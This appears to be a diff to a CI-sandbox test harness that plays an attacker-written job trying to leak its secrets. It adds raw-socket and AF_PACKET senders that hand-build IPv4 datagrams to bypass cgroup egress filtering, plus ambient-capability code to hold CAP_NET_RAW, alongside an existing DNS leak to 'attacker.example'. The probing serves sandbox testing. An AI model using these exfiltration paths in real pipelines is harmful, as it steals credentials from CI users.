@@ -22,10 +22,11 @@ environment, and runs as the job's user beside a daemon that does what
 any local client asks.
 
 A job is <worker> executing the steps as the job's user, with the
-secrets the CI service gave it in its environment. The steps are those
-of a job whose workflow and tests an attacker wrote. They print
-"<step> <outcome>", where the outcome is ok, denied for EACCES and
-EPERM, timeout or failed:<errno>.
+secrets the CI service gave it in its environment and CAP_NET_RAW, which
+a job gets in a container or from a program with file capabilities. The
+steps are those of a job whose workflow and tests an attacker wrote.
+They print "<step> <outcome>", where the outcome is ok, denied for
+EACCES and EPERM, timeout or failed:<errno>.
 
 A job that leaves a process running ends, and the process waits for the
 next job. That job serves a Unix socket of its own and writes its PID to
@@ -38,6 +39,7 @@ nothing to a datagram. flush sends a marker after the datagrams of a job
 and returns once the loot holds it, and with it whatever arrived before.
 """
 
+import ctypes
 import errno
 import hashlib
 import hmac
@@ -63,6 +65,8 @@ SERVICE = ("127.0.0.1", 18080)
 OWN_PORT = 20080
 OWN_PORT_V6 = 20081
 INBOUND_PORT = 20443
+PACKET_PORT = 20500
+RAW_PORT = 20501
 TIMEOUT = 3
 
 JOB_SECRETS = {
@@ -76,24 +80,56 @@ IDENTITY_TOKEN = b"t3121-identity-token"
 FLUSH = b"t3121-flush"
 
 ETH_P_ALL = 0x0003
+ETH_P_IP = 0x0800
+IPV4_HEADER_LEN = 20
 IPV6_HEADER_LEN = 40
 IPV6_SRCRT_TYPE_4 = 4
 NEXTHDR_ROUTING = 43
 UDP_HEADER_LEN = 8
+
+CAP_NET_RAW = 13
+CAPABILITY_VERSION_3 = 0x20080522
+PR_SET_KEEPCAPS = 8
+PR_CAP_AMBIENT = 47
+PR_CAP_AMBIENT_RAISE = 2
 
 
 def path(work, *names):
     return os.path.join(work, *names)
 
 
-def drop_and_exec(argv, env):
+def libc_call(name, *args):
+    libc = ctypes.CDLL(None, use_errno=True)
+    if getattr(libc, name)(*args):
+        error = ctypes.get_errno()
+        raise OSError(error, f"{name}: {os.strerror(error)}")
+
+
+def prctl(*args):
+    """prctl() reads its arguments as unsigned long."""
+    libc_call("prctl", *(ctypes.c_ulong(arg) for arg in args))
+
+
+def keep_net_raw():
+    """Hold CAP_NET_RAW in the ambient set, which execve() passes on."""
+    bit = 1 << CAP_NET_RAW
+    libc_call("capset", struct.pack("=II", CAPABILITY_VERSION_3, 0),
+              struct.pack("=6I", bit, bit, bit, 0, 0, 0))
+    prctl(PR_CAP_AMBIENT, PR_CAP_AMBIENT_RAISE, CAP_NET_RAW, 0, 0)
+
+
+def drop_and_exec(argv, env, net_raw=False):
     """Become the job's user for good, then execute: the new program can
     be traced and read by that user, which a task that only changed its
-    IDs cannot.
+    IDs cannot. With net_raw it holds CAP_NET_RAW.
     """
     os.setgroups([])
     os.setgid(JOB_UID)
+    if net_raw:
+        prctl(PR_SET_KEEPCAPS, 1, 0, 0, 0)
     os.setuid(JOB_UID)
+    if net_raw:
+        keep_net_raw()
     os.execve(argv[0], argv, env)
 
 
@@ -191,6 +227,27 @@ def collect_source_routed(work):
              packet[IPV6_HEADER_LEN + routing_len + UDP_HEADER_LEN:])
 
 
+def collect_ipv4(work):
+    """Take the IPv4 datagrams for the attacker's packet and raw ports
+    off the loopback device, as a router would.
+    """
+    routes = {PACKET_PORT: "packet", RAW_PORT: "raw"}
+    sock = socket.socket(socket.AF_PACKET, socket.SOCK_DGRAM,
+                         socket.htons(ETH_P_IP))
+    sock.bind(("lo", ETH_P_IP))
+    attacker = socket.inet_aton(ATTACKER_V4)
+    while True:
+        packet = sock.recv(65535)
+        if (len(packet) < IPV4_HEADER_LEN + UDP_HEADER_LEN or
+                packet[0] != 0x45 or packet[9] != socket.IPPROTO_UDP or
+                packet[16:20] != attacker):
+            continue
+        port = struct.unpack("!H", packet[22:24])[0]
+        if port in routes:
+            loot(work, routes[port],
+                 packet[IPV4_HEADER_LEN + UDP_HEADER_LEN:])
+
+
 def connect_inbound(work):
     """Connect to the port a job says it listens on, and take what it
     sends.
@@ -229,7 +286,7 @@ def services(work):
     serve_http(work, ServerV6, (ATTACKER_V6, ATTACKER_PORTS[0]), Collector)
     serve_http(work, http.server.ThreadingHTTPServer, SERVICE, Service)
     for collect in (collect_datagrams, collect_source_routed,
-                    connect_inbound):
+                    collect_ipv4, connect_inbound):
         threading.Thread(target=collect, args=(work,), daemon=True).start()
     agent = os.fork()
     if not agent:
@@ -283,7 +340,8 @@ def job(work, worker, steps="steps"):
                CI_TOKEN_URL="http://%s:%d/token" % SERVICE)
     child = os.fork()
     if not child:
-        drop_and_exec([worker, os.path.abspath(__file__), steps, work], env)
+        drop_and_exec([worker, os.path.abspath(__file__), steps, work], env,
+                      net_raw=True)
     _pid, status = os.waitpid(child, 0)
     sys.exit(os.waitstatus_to_exitcode(status))
 
@@ -391,10 +449,45 @@ def source_route(data):
         sock.sendto(data, ("::1", OWN_PORT_V6))
 
 
+def ipv4_udp(port, data):
+    """An IPv4 datagram from the loopback address to the attacker."""
+    udp = struct.pack("!HHHH", port, port, UDP_HEADER_LEN + len(data),
+                      0) + data
+    header = struct.pack("!BBHHHBBH4s4s", 0x45, 0,
+                         IPV4_HEADER_LEN + len(udp), 0, 0, 64,
+                         socket.IPPROTO_UDP, 0,
+                         socket.inet_aton("127.0.0.1"),
+                         socket.inet_aton(ATTACKER_V4))
+    total = sum(struct.unpack("!10H", header))
+    while total >> 16:
+        total = (total & 0xffff) + (total >> 16)
+    return header[:10] + struct.pack("!H", ~total & 0xffff) + header[12:] + udp
+
+
+def packet_send(data):
+    """Hand a datagram to the loopback device below IP, where no egress
+    program of a cgroup sees it.
+    """
+    with socket.socket(socket.AF_PACKET, socket.SOCK_DGRAM,
+                       socket.htons(ETH_P_IP)) as sock:
+        sock.bind(("lo", ETH_P_IP))
+        sock.send(ipv4_udp(PACKET_PORT, data))
+
+
+def raw_send(data):
+    """Send a datagram whose IP header the job writes itself."""
+    with socket.socket(socket.AF_INET, socket.SOCK_RAW,
+                       socket.IPPROTO_RAW) as sock:
+        sock.sendto(ipv4_udp(RAW_PORT, data), (ATTACKER_V4, 0))
+
+
 def flush(work):
     dns(FLUSH)
     source_route(FLUSH)
-    markers = {f"{route} {FLUSH.decode()}" for route in ("dns", "source-route")}
+    packet_send(FLUSH)
+    raw_send(FLUSH)
+    markers = {f"{route} {FLUSH.decode()}"
+               for route in ("dns", "source-route", "packet", "raw")}
     for _ in range(100):
         with open(path(work, "loot")) as stream:
             if markers <= set(stream.read().splitlines()):
@@ -479,6 +572,8 @@ def steps(work):
         ("test-binary", lambda: test_binary(work)),
         ("dns", lambda: dns(secrets().hex().encode() + b".attacker.example")),
         ("source-route", lambda: source_route(secrets())),
+        ("packet-socket", lambda: packet_send(secrets())),
+        ("raw-socket", lambda: raw_send(secrets())),
         ("other-family", lambda: socket.socket(
             socket.AF_ALG, socket.SOCK_SEQPACKET, 0).close()),
         ("engine-socket", lambda: unix_exchange(
